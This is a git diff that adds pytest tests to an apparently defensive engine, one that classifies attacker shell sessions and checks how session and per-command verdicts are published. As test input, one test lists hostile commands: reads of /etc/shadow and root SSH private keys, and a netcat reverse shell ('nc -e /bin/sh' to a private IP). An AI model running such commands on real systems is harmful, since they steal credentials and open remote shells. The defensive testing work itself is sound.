@@ -246,3 +246,43 @@ def test_exit_closes_only_the_logical_session(engine) -> None:
     assert engine.closed is True
     with pytest.raises(RuntimeError, match="session is closed"):
         engine.process("whoami")
+
+
+# ---------------------------------------------------------------------------
+# Round 5: the verdict the operator sees must be the SESSION verdict
+# ---------------------------------------------------------------------------
+def test_session_verdict_certain_when_survivors_collapse(engine) -> None:
+    """The dashboard CLASSIFICATION MIX bug (Round 5): the published `verdict` was
+    the PER-COMMAND fused label, whose mu >= 9/10 test is essentially never true for
+    a single short command — so a session whose survivor set had collapsed to ONE
+    candidate 365 times still read `ambiguous` on every turn. The published label is
+    now the SESSION verdict (certain iff survivors <= CERTAIN_SURVIVORS), and the
+    per-command label rides along as `command_verdict`."""
+    local = LiveSessionEngine.from_artifacts(
+        PROCESSED_DIR, session_id="verdict-wiring", semantic=False)
+    last = None
+    certain_seen = False
+    for command in ("whoami", "cat /etc/shadow", "sudo -l", "cat /root/.ssh/id_rsa",
+                    "cat /root/.ssh/authorized_keys", "ssh-keygen -t rsa",
+                    "nc -e /bin/sh 10.0.4.8 4444"):
+        last = local.process(command)
+        if last.survivors <= 2:
+            certain_seen = True
+            assert last.verdict == "certain", (
+                f"survivors={last.survivors} but verdict={last.verdict!r}: the "
+                "published label must follow the session collapse")
+        else:
+            assert last.verdict == "ambiguous"
+    assert certain_seen, "this sequence must drive the survivor set to <= 2"
+    assert last is not None and last.verdict == "certain"
+    assert last.command_verdict in {"certain", "ambiguous", "unknown"}
+    assert last.as_dict()["command_verdict"] == last.command_verdict
+
+
+def test_refusal_turn_carries_both_verdicts_as_unknown(engine) -> None:
+    """A turn with no observation to classify is `unknown` on BOTH channels."""
+    blank = LiveSessionEngine.from_artifacts(
+        PROCESSED_DIR, session_id="refusal", semantic=False)
+    turn = blank.process("")
+    assert turn.verdict == "unknown"
+    assert turn.command_verdict == "unknown"
